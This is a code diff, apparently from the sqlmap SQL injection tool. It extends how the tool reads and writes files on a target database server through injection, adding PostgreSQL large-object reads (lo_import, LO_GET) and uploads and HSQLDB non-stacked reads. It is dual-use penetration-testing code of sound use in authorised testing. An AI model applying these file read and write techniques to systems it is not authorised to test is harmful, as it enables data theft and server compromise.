@@ -54,6 +54,9 @@ class Filesystem(object):
         if Backend.isDbms(DBMS.MYSQL):
             lengthQuery = "LENGTH(LOAD_FILE('%s'))" % remoteFile
 
+        elif Backend.isDbms(DBMS.PGSQL) and not fileRead and not (conf.direct or isStackingAvailable() or kb.get("gadget")):
+            lengthQuery = "LENGTH(LO_GET(%d))"
+
         elif Backend.isDbms(DBMS.PGSQL) and not fileRead:
             inject.goStacked("INSERT INTO %s(%s) SELECT lo_import('%s')" % (self.fileTblName, self.tblField, remoteFile), silent=True)
 
@@ -83,7 +86,10 @@ class Filesystem(object):
             sameFile = None if fileRead else True
         else:
             logger.debug("checking the length of the remote file '%s'" % remoteFile)
-            remoteFileSize = inject.getValue(lengthQuery, resumeValue=False, expected=EXPECTED.INT, charsetType=CHARSET_TYPE.DIGITS)
+            if "LO_GET(" in lengthQuery:
+                remoteFileSize = self._loQuery(lengthQuery, remoteFile, expected=EXPECTED.INT, charsetType=CHARSET_TYPE.DIGITS)
+            else:
+                remoteFileSize = inject.getValue(lengthQuery, resumeValue=False, expected=EXPECTED.INT, charsetType=CHARSET_TYPE.DIGITS)
             sameFile = None
 
             if isNumPosStrValue(remoteFileSize) or localFileSize == 0 and getUnicode(remoteFileSize) == "0":
@@ -246,7 +252,7 @@ class Filesystem(object):
                         logger.debug(debugMsg)
 
                     fileContent = self.stackedReadFile(remoteFile)
-                elif Backend.isDbms(DBMS.MYSQL) or Backend.isDbms(DBMS.PGSQL) or Backend.isDbms(DBMS.H2) or Backend.isDbms(DBMS.SQLITE):
+                elif Backend.getIdentifiedDbms() in (DBMS.MYSQL, DBMS.PGSQL, DBMS.H2, DBMS.SQLITE, DBMS.HSQLDB):
                     debugMsg = "going to try to read the file with non-stacked query "
                     debugMsg += "SQL injection technique"
                     logger.debug(debugMsg)
@@ -341,9 +347,9 @@ class Filesystem(object):
             logger.debug(debugMsg)
 
             written = self.linesTerminatedWriteFile(localFile, remoteFile, fileType, forceCheck)
-        elif Backend.isDbms(DBMS.SQLITE):
+        elif Backend.isDbms(DBMS.SQLITE) or Backend.isDbms(DBMS.PGSQL):
             debugMsg = "going to upload the file '%s' with " % localFile
-            debugMsg += "'writefile' function"
+            debugMsg += "%s function" % ("'writefile'" if Backend.isDbms(DBMS.SQLITE) else "large object")
             logger.debug(debugMsg)
 
             written = self.nonStackedWriteFile(localFile, remoteFile, fileType, forceCheck)
